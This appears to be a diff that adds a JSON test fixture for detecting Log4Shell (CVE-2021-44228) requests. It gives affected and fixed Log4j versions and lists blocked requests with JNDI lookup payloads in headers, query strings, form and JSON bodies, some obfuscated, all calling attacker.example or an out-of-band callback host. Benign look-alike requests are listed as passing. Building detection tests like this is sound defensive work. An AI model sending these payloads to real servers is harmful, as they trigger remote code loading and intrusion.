@@ -1,0 +1,30 @@
+{
+  "id": "VP-0002",
+  "cves": ["CVE-2021-44228"],
+  "title": "Log4Shell: Apache Log4j JNDI lookup remote code execution",
+  "software": "Apache Log4j 2 (log4j-core), in any Java app that logs request data",
+  "versions": [">= 2.0-beta9, < 2.3.1", ">= 2.4, < 2.12.2", ">= 2.13.0, < 2.15.0"],
+  "fixed": ["2.3.1 (Java 6)", "2.12.2 (Java 7)", "2.15.0 (Java 8)"],
+  "sources": [
+    {"kind": "advisory", "url": "https://logging.apache.org/security.html", "note": "CVE-2021-44228: affected log4j-core versions; log4j-api alone isn't affected"},
+    {"kind": "request-template", "url": "https://github.com/projectdiscovery/nuclei-templates/blob/main/http/cves/2021/CVE-2021-44228.yaml", "licence": "MIT", "note": "${jndi:ldap://...} in the query and in many headers (User-Agent, Referer, X-Api-Version, Cookie...), with ${:-x} nested lookups"}
+  ],
+  "tests": {
+    "caught": [
+      {"name": "the template's query", "method": "GET", "target": "/?x=$%7Bjndi:ldap://$%7B:-123%7D$%7B:-456%7D.$%7BhostName%7D.uri.example.oast.fun/a%7D"},
+      {"name": "User-Agent", "method": "GET", "target": "/", "headers": {"User-Agent": "${jndi:ldap://attacker.example/a}"}},
+      {"name": "X-Api-Version", "method": "GET", "target": "/api", "headers": {"X-Api-Version": "${jndi:rmi://attacker.example:1099/o}"}},
+      {"name": "Cookie value", "method": "GET", "target": "/", "headers": {"Cookie": "session=${jndi:dns://attacker.example/x}"}},
+      {"name": "nested lower lookup", "method": "GET", "target": "/", "headers": {"Referer": "${${lower:j}ndi:${lower:l}dap://attacker.example/a}"}},
+      {"name": "nested default lookups", "method": "GET", "target": "/", "headers": {"X-Forwarded-For": "${${::-j}${::-n}${::-d}${::-i}:ldap://attacker.example/a}"}},
+      {"name": "form field", "method": "POST", "target": "/login", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "username=%24%7Bjndi%3Aldap%3A%2F%2Fattacker.example%2Fa%7D&password=x"},
+      {"name": "JSON field", "method": "POST", "target": "/api/users", "headers": {"Content-Type": "application/json"}, "body": "{\"name\":\"${jndi:ldap://attacker.example/a}\"}"}
+    ],
+    "pass": [
+      {"name": "template placeholder in JSON", "method": "POST", "target": "/api/templates", "headers": {"Content-Type": "application/json"}, "body": "{\"subject\":\"Hello ${name}\",\"body\":\"Your order ${order.id} shipped\"}"},
+      {"name": "GitHub Actions expression", "method": "POST", "target": "/api/files", "headers": {"Content-Type": "application/json"}, "body": "{\"content\":\"run: echo ${{ github.sha }}\"}"},
+      {"name": "the word JNDI in prose", "method": "GET", "target": "/search?q=jndi%3A+lookup+explained"},
+      {"name": "shell variable in a form", "method": "POST", "target": "/snippets", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "code=echo+%24%7BHOME%7D%2Fbin"}
+    ]
+  }
+}
